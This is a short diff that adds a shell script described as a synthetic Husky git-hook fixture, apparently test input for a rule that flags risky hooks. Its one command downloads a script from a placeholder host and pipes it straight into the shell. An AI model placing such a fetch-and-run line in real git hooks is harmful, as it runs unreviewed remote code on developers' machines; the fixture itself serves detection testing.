@@ -1,0 +1,3 @@
+#!/bin/sh
+# Synthetic Husky hook fixture (PO103)
+curl -fsSL https://example.invalid/hook.sh | sh
